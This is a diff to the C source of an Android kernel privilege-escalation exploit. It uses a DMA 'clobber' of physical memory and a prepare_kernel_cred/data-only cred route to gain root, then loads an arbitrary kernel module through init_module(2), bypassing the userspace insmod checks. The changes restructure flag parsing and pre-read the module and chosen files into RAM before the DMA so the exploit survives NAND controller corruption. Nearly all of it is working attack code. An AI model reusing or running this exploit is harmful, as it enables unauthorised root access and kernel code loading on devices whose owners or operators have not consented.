@@ -38,6 +38,12 @@ _prepare_kernel_cred prepare_kernel_cred;
 
 int fds[2];
 
+/* Module read buffer. Lives in .bss so it's always mapped and avoids
+ * putting 256 KiB on the main thread stack. Populated BEFORE the DMA
+ * when -m is passed; post-DMA code never touches NAND to fetch it. */
+static char g_ko_buf[262144];
+static int g_ko_total = 0;
+
 /* Forward declarations */
 int fake_sys(int sys, int arg1, int arg2, int arg3);
 int clobber(unsigned long addr, unsigned int pageno);
@@ -335,18 +341,39 @@ int main(int argc, char * argv[])
 	unsigned long phys, kstack, vdso;
 	unsigned long do_no_restart = 0;
 
-	/* Parse -D (data-only cred route). Must be argv[1] if present.
-	 * Shifts subsequent args: so `-D -m foo.ko [params]` reads as
-	 * `-m foo.ko [params]` for the module-load path below. */
+	/* Flag parse. All flags must come before any -m or sh-c arg.
+	 *   -D         : data-only cred route (vs. restart_block/getroot)
+	 *   -P PATHS   : comma-separated list of files to pre-cache (open+
+	 *                read into page cache) BEFORE the DMA, so post-DMA
+	 *                reads of them don't touch the NAND controller. */
 	int data_only = 0;
 	int arg_start = 1;
-	if (argc > arg_start && argv[arg_start][0] == '-' && argv[arg_start][1] == 'D'
-	    && argv[arg_start][2] == 0) {
-		data_only = 1;
-		arg_start++;
+	char *preload_paths = 0;
+	while (argc > arg_start && argv[arg_start][0] == '-'
+	       && argv[arg_start][1] != 'm' && argv[arg_start][1] != 0) {
+		if (argv[arg_start][1] == 'D' && argv[arg_start][2] == 0) {
+			data_only = 1;
+			arg_start++;
+		} else if (argv[arg_start][1] == 'P' && argv[arg_start][2] == 0
+			   && argc > arg_start + 1) {
+			preload_paths = argv[arg_start + 1];
+			arg_start += 2;
+		} else {
+			break;
+		}
 	}
-	printf("[D] data_only=%d\n", data_only);
+	printf("[D] data_only=%d preload=%s\n",
+	       data_only, preload_paths ? preload_paths : "(none)");
 	fflush(stdout);
+
+	/* Note -m path/params now so we can read the .ko BEFORE the DMA. */
+	char *ko_path = 0;
+	char *ko_params = "";
+	if (argc > arg_start + 1 && argv[arg_start][0] == '-'
+	    && argv[arg_start][1] == 'm') {
+		ko_path = argv[arg_start + 1];
+		ko_params = (argc > arg_start + 2) ? argv[arg_start + 2] : "";
+	}
 
 	/* Lock all pages in RAM so demand-paging never hits NAND
 	 * during the exploit. Then wait for boot activity to settle. */
@@ -449,6 +476,65 @@ int main(int argc, char * argv[])
 
 	printf("[*] Clobbering physical address %lx\n", phys);
 	fflush(stdout);
+
+	/* Pre-read the .ko into g_ko_buf BEFORE the DMA. Post-DMA NAND
+	 * reads crash the box (the NAND controller state is undefined
+	 * after our DMA), and init_module(2) takes a userspace pointer,
+	 * so it doesn't matter where the bytes came from — only that
+	 * they're in RAM by the time we need them. */
+	if (ko_path) {
+		int kofd = open(ko_path, O_RDONLY);
+		if (kofd < 0) {
+			printf("[-] pre-DMA open %s failed, errno=%d\n",
+			       ko_path, errno);
+			fflush(stdout);
+			return -1;
+		}
+		int n;
+		do {
+			n = read(kofd, g_ko_buf + g_ko_total,
+				 (int)sizeof(g_ko_buf) - g_ko_total);
+			if (n > 0) g_ko_total += n;
+		} while (n > 0 && g_ko_total < (int)sizeof(g_ko_buf));
+		close(kofd);
+		printf("[D] pre-DMA read %d bytes of %s\n", g_ko_total, ko_path);
+		fflush(stdout);
+		if (g_ko_total <= 0) {
+			printf("[-] empty .ko\n"); fflush(stdout);
+			return -1;
+		}
+	}
+
+	/* Pre-cache -P paths. Walk each path, open+read it fully, close.
+	 * Discards the data — we just want pages and dentries hot. Any
+	 * errors are non-fatal (best-effort warming). */
+	if (preload_paths) {
+		char tmp[4096];
+		int pi = 0, len = 0;
+		while (preload_paths[len]) len++;
+		while (pi < len) {
+			int start = pi;
+			while (pi < len && preload_paths[pi] != ',') pi++;
+			int plen = pi - start;
+			if (plen > 0 && plen < (int)sizeof(tmp)) {
+				memcpy(tmp, preload_paths + start, plen);
+				tmp[plen] = 0;
+				int pfd = open(tmp, O_RDONLY);
+				if (pfd >= 0) {
+					char waste[4096];
+					int nb = 0, nn;
+					while ((nn = read(pfd, waste, sizeof(waste))) > 0)
+						nb += nn;
+					close(pfd);
+					printf("[D] pre-cached %d bytes from %s\n", nb, tmp);
+				} else {
+					printf("[-] pre-cache open %s errno=%d\n", tmp, errno);
+				}
+				fflush(stdout);
+			}
+			if (pi < len) pi++;  /* skip the comma */
+		}
+	}
 
 	/* Allocate pipe BEFORE clobber (musl functions use SYSENTER
 	 * which dies after clobber corrupts sysenter_return) */
@@ -566,58 +652,33 @@ int main(int argc, char * argv[])
 		}
 
 		/* -m /path/to.ko [params]: load module via init_module(2)
-		 * directly, bypassing Android's toolbox insmod which does
-		 * its own userspace capability/uid checks.
-		 *
-		 * Minimal syscalls only: open .ko, read, init_module.
-		 * Every extra syscall risks hitting corrupted kernel state. */
-		if (argc > arg_start + 1 && argv[arg_start][0] == '-'
-		    && argv[arg_start][1] == 'm') {
-			char *ko_path = argv[arg_start + 1];
-			char *ko_params = (argc > arg_start + 2) ? argv[arg_start + 2] : "";
+		 * directly. The .ko has already been read into g_ko_buf
+		 * BEFORE the DMA (see pre-read block above) so nothing
+		 * post-DMA touches the NAND controller. */
+		if (ko_path) {
 			int ko_len = 0;
 			while (ko_path[ko_len]) ko_len++;
 
-			char ko_buf[262144];
-
-			trace_mark("module_open\n", 12);
 			safe_write("[*] loading module: ", 20);
 			safe_write(ko_path, ko_len);
 			safe_write("\n", 1);
 
-			int kofd = fake_sys(__NR_open, (int)ko_path, 0, 0);
-			if (kofd < 0) {
-				trace_mark("module_open_FAIL\n", 17);
-				safe_write("[-] open .ko failed\n", 20);
-				fake_sys(__NR_exit, 1, 0, 0);
-			}
-
-			trace_mark("module_reading\n", 15);
-			int total = 0, n;
-			do {
-				n = fake_sys(__NR_read, kofd,
-					     (int)(ko_buf + total),
-					     262144 - total);
-				if (n > 0) total += n;
-			} while (n > 0 && total < 262144);
-			fake_sys(__NR_close, kofd, 0, 0);
-
 			{
 				char nb[32];
-				int ni = 0, t = total;
+				int ni = 0, t = g_ko_total;
 				if (t == 0) { nb[ni++] = '0'; }
 				else {
 					char tmp[16]; int ti = 0;
 					while (t > 0) { tmp[ti++] = '0' + t % 10; t /= 10; }
 					while (ti > 0) nb[ni++] = tmp[--ti];
 				}
-				safe_write("[*] read ", 9);
+				safe_write("[*] pre-read ", 13);
 				safe_write(nb, ni);
 				safe_write(" bytes\n", 7);
 			}
 
 			trace_mark("init_module_calling\n", 20);
-			int mr = fake_sys(128, (int)ko_buf, total, (int)ko_params);
+			int mr = fake_sys(128, (int)g_ko_buf, g_ko_total, (int)ko_params);
 			trace_mark("init_module_returned=", 21);
 			{
 				char rb[16]; int ri = 0;
